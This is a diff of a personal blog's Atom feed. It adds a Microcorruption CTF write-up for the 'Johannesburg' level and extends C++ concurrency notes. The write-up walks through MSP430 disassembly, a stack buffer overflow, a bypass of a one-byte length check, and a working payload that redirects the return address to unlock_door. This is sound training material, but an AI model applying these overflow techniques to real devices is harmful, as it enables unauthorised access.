@@ -1,45 +1,90 @@
 <?xml version="1.0" encoding="utf-8"?>
-<feed xmlns="http://www.w3.org/2005/Atom"><title>maxmcl.bitbucket.io</title><link href="https://maxmcl.bitbucket.io/" rel="alternate"></link><link href="https://maxmcl.bitbucket.io/feeds/all.atom.xml" rel="self"></link><id>https://maxmcl.bitbucket.io/</id><updated>2022-02-15T00:00:00-05:00</updated><entry><title>Reviewing Rust's sepcial types</title><link href="https://maxmcl.bitbucket.io/blog/rust-special-types/" rel="alternate"></link><published>2022-02-15T00:00:00-05:00</published><updated>2022-02-15T00:00:00-05:00</updated><author><name>maxmcl</name></author><id>tag:maxmcl.bitbucket.io,2022-02-15:/blog/rust-special-types/</id><summary type="html">&lt;p&gt;Rust has quite a few funky types&lt;/p&gt;
-</summary><content type="html">&lt;aside class="contents" id="contents"&gt;
+<feed xmlns="http://www.w3.org/2005/Atom"><title>maxmcl.bitbucket.io</title><link href="https://maxmcl.bitbucket.io/" rel="alternate"></link><link href="https://maxmcl.bitbucket.io/feeds/all.atom.xml" rel="self"></link><id>https://maxmcl.bitbucket.io/</id><updated>2022-04-08T00:00:00-05:00</updated><entry><title>Writeups of some Microcorruption CTF challenges</title><link href="https://maxmcl.bitbucket.io/blog/microcorruption/" rel="alternate"></link><published>2022-04-08T00:00:00-05:00</published><updated>2022-04-08T00:00:00-05:00</updated><author><name>maxmcl</name></author><id>tag:maxmcl.bitbucket.io,2022-04-08:/blog/microcorruption/</id><summary type="html">&lt;p&gt;Writeups of the challenges&lt;/p&gt;
+</summary><content type="html">&lt;p&gt;Writeups of some of the &lt;a href="https://microcorruption.com/"&gt;Microcorruption CTF challenges&lt;/a&gt;.&lt;/p&gt;
+&lt;aside class="contents" id="contents"&gt;
 &lt;h3&gt;Contents&lt;/h3&gt;
 &lt;ul&gt;
-&lt;li&gt;&lt;a href="#box" id="id1"&gt;Box&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="#pin" id="id2"&gt;Pin&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="#cell" id="id3"&gt;Cell&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="#refcell" id="id4"&gt;RefCell&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="#rc" id="id5"&gt;Rc&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="#arc" id="id6"&gt;Arc&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="#unsafecell" id="id7"&gt;UnsafeCell&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="#phantomdata" id="id8"&gt;PhantomData&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="#johannesburg" id="id1"&gt;Johannesburg&lt;/a&gt;&lt;/li&gt;
 &lt;/ul&gt;
 &lt;/aside&gt;
 &lt;p&gt;&lt;/p&gt;
-&lt;section id="box"&gt;
-&lt;h2&gt;&lt;a href="#box"&gt;Box&lt;/a&gt;&lt;/h2&gt;
+&lt;section id="johannesburg"&gt;
+&lt;h2&gt;&lt;a href="#johannesburg"&gt;Johannesburg&lt;/a&gt;&lt;/h2&gt;
+&lt;p&gt;Fun fact, this is a city in South Africa. Would never have guessed given the name.&lt;/p&gt;
+&lt;p&gt;This challenge closely ressembles &lt;cite&gt;Cusco&lt;/cite&gt;, but with an extra twist.&lt;/p&gt;
+&lt;p&gt;Like in the previous challenges, we have a &lt;cite&gt;main&lt;/cite&gt; that simply calls the &lt;cite&gt;login&lt;/cite&gt; function:&lt;/p&gt;
+&lt;pre class="m-code"&gt;452c &amp;lt;login&amp;gt;
+452c:  3150 eeff      add     #0xffee, sp
+4530:  f140 e600 1100 mov.b   #0xe6, 0x11(sp)
+4536:  3f40 7c44      mov     #0x447c &amp;quot;Enter the password to continue.&amp;quot;, r15
+453a:  b012 f845      call    #0x45f8 &amp;lt;puts&amp;gt;
+453e:  3f40 9c44      mov     #0x449c &amp;quot;Remember: passwords are between 8 and 16 characters.&amp;quot;, r15
+4542:  b012 f845      call    #0x45f8 &amp;lt;puts&amp;gt;
+4546:  3e40 3f00      mov     #0x3f, r14
+454a:  3f40 0024      mov     #0x2400, r15
+454e:  b012 e845      call    #0x45e8 &amp;lt;getsn&amp;gt;
+4552:  3e40 0024      mov     #0x2400, r14
+4556:  0f41           mov     sp, r15
+4558:  b012 2446      call    #0x4624 &amp;lt;strcpy&amp;gt;
+455c:  0f41           mov     sp, r15
+455e:  b012 5244      call    #0x4452 &amp;lt;test_password_valid&amp;gt;
+4562:  0f93           tst     r15
+4564:  0524           jz      #0x4570 &amp;lt;login+0x44&amp;gt;
+4566:  b012 4644      call    #0x4446 &amp;lt;unlock_door&amp;gt;
+456a:  3f40 d144      mov     #0x44d1 &amp;quot;Access granted.&amp;quot;, r15
+456e:  023c           jmp     #0x4574 &amp;lt;login+0x48&amp;gt;
+4570:  3f40 e144      mov     #0x44e1 &amp;quot;That password is not correct.&amp;quot;, r15
+4574:  b012 f845      call    #0x45f8 &amp;lt;puts&amp;gt;
+4578:  f190 e600 1100 cmp.b   #0xe6, 0x11(sp)
+457e:  0624           jeq     #0x458c &amp;lt;login+0x60&amp;gt;
+4580:  3f40 ff44      mov     #0x44ff &amp;quot;Invalid Password Length: password too long.&amp;quot;, r15
+4584:  b012 f845      call    #0x45f8 &amp;lt;puts&amp;gt;
+4588:  3040 3c44      br      #0x443c &amp;lt;__stop_progExec__&amp;gt;
+458c:  3150 1200      add     #0x12, sp
+4590:  3041           ret&lt;/pre&gt;
+&lt;p&gt;The new additions are&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;a &lt;cite&gt;strcpy&lt;/cite&gt; call on &lt;cite&gt;0x4558&lt;/cite&gt;&lt;/li&gt;
+&lt;li&gt;an extra &lt;cite&gt;br&lt;/cite&gt; instruction on &lt;cite&gt;0x4588&lt;/cite&gt; that directly terminates the program&lt;/li&gt;
+&lt;li&gt;a &lt;cite&gt;cmp.b&lt;/cite&gt; instruction that compares byte 11 from the stack pointer to &lt;cite&gt;0xe6&lt;/cite&gt;&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;The winning condition still seems to be to make &lt;cite&gt;r15&lt;/cite&gt; non zero after the call to
+&lt;cite&gt;test_password_valid&lt;/cite&gt; returns. That being said, we still do not have access to
+the code that validates the password (provided by an hardware &lt;cite&gt;interrupt&lt;/cite&gt; call),
+so it seem likely we must &lt;cite&gt;smash the stack&lt;/cite&gt; like in &lt;cite&gt;Cusco&lt;/cite&gt;.&lt;/p&gt;
+&lt;p&gt;The buffer overflow vulnerability is still present, as 63 bytes (as opposed to
+the supposedly 16 bytes length maximum mentioned in the challenge) are allocated in
+register 14 on &lt;cite&gt;0x4546&lt;/cite&gt; as input argument to the &lt;cite&gt;getsn&lt;/cite&gt; function that loads our
+input.&lt;/p&gt;
+&lt;p&gt;Using Python, we can craft a simple &lt;cite&gt;pattern&lt;/cite&gt; payload to get a better sense of
+what we might be able to overflow:&lt;/p&gt;
+&lt;pre class="m-code"&gt;&lt;span class="o"&gt;&amp;gt;&amp;gt;&amp;gt;&lt;/span&gt; &lt;span class="nb"&gt;print&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s2"&gt;&amp;quot;&amp;quot;&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;join&lt;/span&gt;&lt;span class="p"&gt;([&lt;/span&gt;&lt;span class="sa"&gt;f&lt;/span&gt;&lt;span class="s2"&gt;&amp;quot;&lt;/span&gt;&lt;span class="si"&gt;{&lt;/span&gt;&lt;span class="n"&gt;x&lt;/span&gt;&lt;span class="si"&gt;}{&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;Z&amp;#39;&lt;/span&gt;&lt;span class="o"&gt;*&lt;/span&gt;&lt;span class="mi"&gt;3&lt;/span&gt;&lt;span class="si"&gt;}&lt;/span&gt;&lt;span class="s2"&gt;&amp;quot;&lt;/span&gt; &lt;span class="k"&gt;for&lt;/span&gt; &lt;span class="n"&gt;x&lt;/span&gt; &lt;span class="ow"&gt;in&lt;/span&gt; &lt;span class="n"&gt;string&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;ascii_lowercase&lt;/span&gt;&lt;span class="p"&gt;]))&lt;/span&gt;
+&lt;span class="o"&gt;&amp;gt;&amp;gt;&amp;gt;&lt;/span&gt; &lt;span class="s1"&gt;&amp;#39;aZZZbZZZcZZZdZZZeZZZfZZZgZZZhZZZiZZZjZZZkZZZlZZZmZZZnZZZoZZZpZZZqZZZrZZZsZZZtZZZuZZZvZZZwZZZxZZZyZZZzZZZ&amp;#39;&lt;/span&gt;&lt;/pre&gt;
+&lt;p&gt;Setting a breakpoint on &lt;cite&gt;0x4562&lt;/cite&gt;, we can check to see what happens with &lt;cite&gt;r15&lt;/cite&gt; after
+we provided this input. Unfortunately it is 0, which means the jump on &lt;cite&gt;0x4564&lt;/cite&gt;
+will take us to &lt;cite&gt;0x4570&lt;/cite&gt;, where we can notice the first interesting thing:&lt;/p&gt;
+&lt;pre class="m-code"&gt;&amp;gt; r sp+11
+   43fd:   5a5a 5a66 5a5a 5a67  ZZZfZZZg
+   4405:   5a5a 5a68 5a5a 5a69  ZZZhZZZi
+   440d:   5a5a 5a6a 5a5a 5a6b  ZZZjZZZk
+   4415:   5a5a 5a6c 5a5a 5a6d  ZZZlZZZm&lt;/pre&gt;
+&lt;p&gt;Reading the 11th byte from the stack pointer, we are actually within our payload,
+which overflowed the memory allocated for the frame on the stack. This means
+that we can now replace the the 17th offset from our payload (1 byte after &lt;cite&gt;e&lt;/cite&gt;)
+by &lt;cite&gt;0xe6&lt;/cite&gt; to pass the check on &lt;cite&gt;0x4578&lt;/cite&gt;. This actually lets us jump to
+&lt;cite&gt;0x458c&lt;/cite&gt;, where we read one byte after the location we just read, meaning we
+also have control over it. We can finally put the return address to the function
+that unlocks the lock right at that offset to complete the challenge:&lt;/p&gt;
+&lt;pre class="m-code"&gt;4566:  b012 4644      call    #0x4446 &amp;lt;unlock_door&amp;gt;&lt;/pre&gt;
+&lt;p&gt;which is &lt;cite&gt;0x4446&lt;/cite&gt;. Minding the endianness, we can craft the following payload:&lt;/p&gt;
+&lt;pre class="m-code"&gt;&lt;span class="o"&gt;&amp;gt;&amp;gt;&amp;gt;&lt;/span&gt; &lt;span class="nb"&gt;print&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="nb"&gt;bytearray&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="sa"&gt;b&lt;/span&gt;&lt;span class="s2"&gt;&amp;quot;A&amp;quot;&lt;/span&gt; &lt;span class="o"&gt;*&lt;/span&gt; &lt;span class="mi"&gt;17&lt;/span&gt; &lt;span class="o"&gt;+&lt;/span&gt; &lt;span class="nb"&gt;bytearray&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;fromhex&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s2"&gt;&amp;quot;e64446&amp;quot;&lt;/span&gt;&lt;span class="p"&gt;))&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;hex&lt;/span&gt;&lt;span class="p"&gt;())&lt;/span&gt;
+&lt;span class="o"&gt;&amp;gt;&amp;gt;&amp;gt;&lt;/span&gt; &lt;span class="mf"&gt;4141414141414141414141414141414141e64446&lt;/span&gt;&lt;/pre&gt;
+&lt;p&gt;And we see the confirmation of success&lt;/p&gt;
+&lt;pre&gt;Our operatives are entering the building.
+Go back to the world map to see what new warehouses they find.
+The CPU completed in 6311 cycles.&lt;/pre&gt;
 &lt;/section&gt;
-&lt;section id="pin"&gt;
-&lt;h2&gt;&lt;a href="#pin"&gt;Pin&lt;/a&gt;&lt;/h2&gt;
-&lt;/section&gt;
-&lt;section id="cell"&gt;
-&lt;h2&gt;&lt;a href="#cell"&gt;Cell&lt;/a&gt;&lt;/h2&gt;
-&lt;/section&gt;
-&lt;section id="refcell"&gt;
-&lt;h2&gt;&lt;a href="#refcell"&gt;RefCell&lt;/a&gt;&lt;/h2&gt;
-&lt;/section&gt;
-&lt;section id="rc"&gt;
-&lt;h2&gt;&lt;a href="#rc"&gt;Rc&lt;/a&gt;&lt;/h2&gt;
-&lt;/section&gt;
-&lt;section id="arc"&gt;
-&lt;h2&gt;&lt;a href="#arc"&gt;Arc&lt;/a&gt;&lt;/h2&gt;
-&lt;p&gt;&lt;cite&gt;Rc&lt;/cite&gt;'s thread safe brother.&lt;/p&gt;
-&lt;/section&gt;
-&lt;section id="unsafecell"&gt;
-&lt;h2&gt;&lt;a href="#unsafecell"&gt;UnsafeCell&lt;/a&gt;&lt;/h2&gt;
-&lt;/section&gt;
-&lt;section id="phantomdata"&gt;
-&lt;h2&gt;&lt;a href="#phantomdata"&gt;PhantomData&lt;/a&gt;&lt;/h2&gt;
-&lt;/section&gt;
-</content><category term="blog"></category><category term="Rust"></category><category term="software development"></category></entry><entry><title>Lessons from Effective Modern C++ 14</title><link href="https://maxmcl.bitbucket.io/blog/emcpp/" rel="alternate"></link><published>2021-11-08T00:00:00-05:00</published><updated>2021-11-08T00:00:00-05:00</updated><author><name>maxmcl</name></author><id>tag:maxmcl.bitbucket.io,2021-11-08:/blog/emcpp/</id><summary type="html">&lt;p&gt;My personal notes from the book&lt;/p&gt;
+</content><category term="blog"></category><category term="CTF"></category><category term="assembly"></category><category term="low level"></category></entry><entry><title>Lessons from Effective Modern C++ 14</title><link href="https://maxmcl.bitbucket.io/blog/emcpp/" rel="alternate"></link><published>2021-11-08T00:00:00-05:00</published><updated>2021-11-08T00:00:00-05:00</updated><author><name>maxmcl</name></author><id>tag:maxmcl.bitbucket.io,2021-11-08:/blog/emcpp/</id><summary type="html">&lt;p&gt;My personal notes from the book&lt;/p&gt;
 </summary><content type="html">&lt;p&gt;My personal notes from &lt;a href="https://www.oreilly.com/library/view/effective-modern-c/9781491908419/"&gt;Scott Meyer's awesome book&lt;/a&gt;.&lt;/p&gt;
 &lt;aside class="contents" id="contents"&gt;
 &lt;h3&gt;Contents&lt;/h3&gt;
@@ -59,7 +104,7 @@
 &lt;li&gt;&lt;a href="#item-32" id="id13"&gt;Item 32&lt;/a&gt;&lt;/li&gt;
 &lt;li&gt;&lt;a href="#item-33" id="id14"&gt;Item 33&lt;/a&gt;&lt;/li&gt;
 &lt;li&gt;&lt;a href="#item-34" id="id15"&gt;Item 34&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="#item-35" id="id16"&gt;Item 35&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="#item-35-36-37" id="id16"&gt;Item 35, 36, 37&lt;/a&gt;&lt;/li&gt;
 &lt;/ul&gt;
 &lt;/aside&gt;
 &lt;p&gt;&lt;/p&gt;
@@ -392,8 +437,8 @@ instead of rvalue)&lt;/dd&gt;
 &lt;li&gt;The way arguments passed to a bind are stored (value or ref) is also less clear.&lt;/li&gt;
 &lt;/ul&gt;
 &lt;/section&gt;
-&lt;section id="item-35"&gt;
-&lt;h2&gt;&lt;a href="#item-35"&gt;Item 35&lt;/a&gt;&lt;/h2&gt;
+&lt;section id="item-35-36-37"&gt;
+&lt;h2&gt;&lt;a href="#item-35-36-37"&gt;Item 35, 36, 37&lt;/a&gt;&lt;/h2&gt;
 &lt;p&gt;C++11 introduced concurrency into the language and stdlib.&lt;/p&gt;
 &lt;p&gt;Prefer task-based over thread-based: use &lt;cite&gt;std::async&lt;/cite&gt; instead of managing &lt;cite&gt;std::thread&lt;/cite&gt;&lt;/p&gt;
 &lt;p&gt;&lt;cite&gt;std::async&lt;/cite&gt; returns a &lt;cite&gt;future&lt;/cite&gt;, which will contain the result of the concurrent task.
@@ -404,6 +449,12 @@ It also contains the exception (access both through &lt;cite&gt;get&lt;/cite&gt;
 &lt;li&gt;&lt;em&gt;Software threads&lt;/em&gt;: threads managed by the OS&lt;/li&gt;
 &lt;li&gt;&lt;em&gt;`std::thread`s&lt;/em&gt;: C++ objects that are handles on software (OS) threads&lt;/li&gt;
 &lt;/ol&gt;
+&lt;p&gt;Using async lets the thread management be done by the stdlib.&lt;/p&gt;
+&lt;p&gt;Mixes poorly with &lt;cite&gt;thread_local&lt;/cite&gt; because no guarantee where the task will run
+(depends on the policy used with &lt;cite&gt;async&lt;/cite&gt; and where &lt;cite&gt;wait/get&lt;/cite&gt; are called.&lt;/p&gt;
+&lt;p&gt;Declare threads last in a class: they may start running right after initialization,
+so we must make sure all data members are initialized before they run in case
+they need to access the state.&lt;/p&gt;
 &lt;/section&gt;
 </content><category term="blog"></category><category term="C++"></category><category term="software development"></category></entry><entry><title>Notes on scales, modes and chords</title><link href="https://maxmcl.bitbucket.io/blog/scales-and-modes/" rel="alternate"></link><published>2020-12-31T00:00:00-05:00</published><updated>2020-12-31T00:00:00-05:00</updated><author><name>maxmcl</name></author><id>tag:maxmcl.bitbucket.io,2020-12-31:/blog/scales-and-modes/</id><summary type="html">&lt;p&gt;Things I learned about music scales and their modes&lt;/p&gt;
 </summary><content type="html">&lt;p&gt;I recently started learning more about music theory and decided to create this
